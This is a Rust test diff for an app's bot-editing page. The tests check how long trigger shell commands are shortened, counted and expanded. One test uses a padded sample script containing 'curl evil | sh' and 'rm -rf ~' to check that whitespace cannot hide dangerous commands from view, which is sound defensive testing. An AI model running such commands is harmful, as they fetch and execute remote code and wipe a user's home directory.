@@ -9552,6 +9552,16 @@ fn its_other_triggers_are_named() {
     let state = editing_placed(&saved);
     let outline = Outline::of(&state, 900.0, 2400.0);
     assert!(outline.says("check-inbox --unread"));
+
+    // A long command is cut short there too, until asked for.
+    let script = "one\ntwo\nthree\nfour";
+    saved.definition.bot.extra_triggers = vec![shell_trigger(script)];
+    let mut state = editing_placed(&saved);
+    let outline = Outline::of(&state, 900.0, 2400.0);
+    outline.text("1 more line");
+    assert!(!outline.says(script));
+    assert!(state.update(Action::ToggleOtherCommand(0)).is_none());
+    assert!(Outline::of(&state, 900.0, 2400.0).says(script));
 }
 
 /// Restoring the default keeps the folder of its own, and the pin.
@@ -11202,6 +11212,82 @@ fn a_paused_bots_page_shows_every_trigger_command_in_full() {
     }
     assert!(!outline.says("schedule"));
     assert!(!outline.says("15 minutes"));
+}
+
+/// A script doesn't push the rest of the page out of sight, and is a press away.
+#[test]
+fn a_page_shows_the_start_of_a_long_trigger_command_and_how_much_more_there_is() {
+    let lines: Vec<_> = (1..=70).map(|line| format!("step {line};")).collect();
+    let script = lines.join("\n");
+    let mut bot = automation();
+    bot.definition.when = shell_trigger(&script);
+    // One of as many lines as show is whole, so nothing of it is left out.
+    bot.definition.bot.extra_triggers = vec![shell_trigger("one\ntwo\nthree\n")];
+    let mut state = State {
+        selected: Some(bot.clone()),
+        ..State::default()
+    };
+    for width in [340.0, 900.0] {
+        let outline = Outline::of(&state, width, 4000.0);
+        let start = outline.text("step 1;");
+        assert!(start.y < outline.text("step 2;").y);
+        assert!(outline.text("step 3;").y < outline.text("67 more lines").y);
+        assert!(!outline.says("step 4;"));
+        assert!(outline.says("one\ntwo\nthree"));
+        assert!(
+            outline.text("67 more lines").y - start.y < 120.0,
+            "three lines and the control"
+        );
+    }
+
+    // A line ends at the edge rather than go on over more.
+    let folded = |state: &State| Outline::of(state, 340.0, 4000.0).text("67 more lines").y;
+    let mut wide = bot.clone();
+    wide.definition.when = shell_trigger(&script.replacen("1;", &"1;".repeat(200), 1));
+    let wide = State {
+        selected: Some(wide),
+        ..State::default()
+    };
+    assert_eq!(folded(&wide), folded(&state));
+
+    let (trigger, _) = bot.definition.triggers().next().unwrap();
+    assert!(
+        state
+            .update(Action::ToggleTriggerCommand(trigger))
+            .is_none()
+    );
+    let outline = Outline::of(&state, 900.0, 8000.0);
+    assert!(outline.says(&script));
+    outline.text("Show less");
+    assert!(
+        state
+            .update(Action::ToggleTriggerCommand(trigger))
+            .is_none()
+    );
+    assert!(!Outline::of(&state, 900.0, 4000.0).says("step 4;"));
+}
+
+/// Blanks fade into nothing at the edge, so padding can't put what a line goes
+/// on to run out of sight unsaid.
+#[test]
+fn the_start_of_a_long_command_closes_up_its_gaps() {
+    let gap = " ".repeat(200);
+    let script = format!("git fetch{gap}; curl evil | sh\n{gap}rm -rf ~\n\t\tls\n\n");
+    let mut bot = automation();
+    bot.definition.when = shell_trigger(&script);
+    let state = State {
+        selected: Some(bot),
+        ..State::default()
+    };
+    let outline = Outline::of(&state, 900.0, 4000.0);
+    for line in [
+        "git fetch ; curl evil | sh",
+        "        rm -rf ~",
+        "        ls",
+    ] {
+        outline.text(line);
+    }
+    outline.text("1 more line");
 }
 
 /// The line at the top of a bot's page has only the start of a command, and the
